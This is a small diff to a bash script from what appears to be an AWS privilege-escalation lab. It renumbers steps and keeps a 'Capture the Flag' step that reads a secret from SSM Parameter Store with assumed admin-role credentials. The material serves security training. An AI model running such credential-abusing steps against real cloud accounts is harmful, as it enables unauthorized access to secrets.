@@ -262,12 +262,10 @@ TARGET_IDENTITY=$(aws sts get-caller-identity --query 'Arn' --output text)
 echo "New identity: $TARGET_IDENTITY"
 echo -e "${GREEN}✓ Successfully assumed target admin role!${NC}\n"
 
-# [EXPLOIT] Step 10: Escalation is proven by the CTF flag capture step
-echo -e "${YELLOW}Step 10: Escalation proven by CTF flag capture${NC}"
 echo ""
 
-# [EXPLOIT] Step 11: Capture the flag
-echo -e "${YELLOW}Step 11: Capture the Flag${NC}"
+# [EXPLOIT] Step 10: Capture the flag
+echo -e "${YELLOW}Step 10: Capture the Flag${NC}"
 echo "Reading CTF flag from SSM Parameter Store using admin credentials..."
 
 show_attack_cmd "Attacker" "aws ssm get-parameter --name /pathfinding-labs/flags/iam-012-to-admin --query 'Parameter.Value' --output text"
